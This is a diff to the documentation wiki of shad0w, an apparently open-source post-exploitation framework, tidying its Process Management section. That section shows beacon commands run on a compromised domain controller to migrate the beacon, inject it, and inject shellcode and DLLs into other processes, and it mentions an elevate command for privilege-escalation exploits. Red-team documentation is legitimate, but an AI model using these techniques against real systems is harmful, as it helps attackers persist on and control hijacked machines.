@@ -30,6 +30,7 @@
 
 [Interacting with Beacons](https://github.com/bats3c/shad0w/wiki#interacting-with-beacons)  
 * [File System](https://github.com/bats3c/shad0w/wiki#file-system)  
+* [Process Management](https://github.com/bats3c/shad0w/wiki#process-management)  
 ***
 
 # Introduction
@@ -321,33 +322,40 @@ shad0w(SYSTEM@DC01) ≫ mkdir tools
 
 ### Process Management
 
-It's important that once you have an active beacon you are not confined to a single process and are able to list, migrate and spawn new beacons and processes as much as you see fit. It's possible to do all of this with shad0w.
+It is important once you have an active beacon, you are not confined to a single process. Shad0w allows you to list, migrate and spawn new beacons and processes.
 
-Using the getpid you can get infomation about the process the beacon is running in.
+Use `getpid` to get information about the process the beacon is running in.
 
+```
 shad0w(SYSTEM@DC01) ≫ getpid
-shad0w_getpid
+```
 
-With the ps command you can list all the current processes and some infomation about them.
+Use `ps` to list all the current processes and information about them.
 
+```
 shad0w(SYSTEM@DC01) ≫ ps
-shad0w_ps
+```
 
-If you decide to move from the current process you can use a range of options. To simply move the current beacon fully into a new process you can use the migrate command.
+Use `migrate` to move the current beacon into a new process.
 
+```
 shad0w(SYSTEM@DC01) ≫ migrate -p 4404
-shad0w_migrate_2
+```
 
-To inject a new copy of the current beacon into a process you can using the binject command.
+Use `binject` to inject a new copy of the current beacon into another process.
 
+```
 shad0w(SYSTEM@DC01) ≫ binject -p 4404
-shad0w_binject_2
+```
 
-It is also possible to inject both raw shellcode and DLLs into processes. This can be done using the shinject and dllinject.
+Use `shinject` and `dllinject` to inject both raw shellcode and DLLs into a process.
 
+```
 shad0w(SYSTEM@DC01) ≫ shinject -p 8725 -f shellcode.bin
 shad0w(SYSTEM@DC01) ≫ dllinject -p 4267 -f yourfile.dll
-Privilege Escalation
+```
+
+# Privilege Escalation
 
 There is built in support for privilage escalation via the elevate command. To list the avaliable exploits you can use the -l command and the -c an -u to both check and use an exploit
 
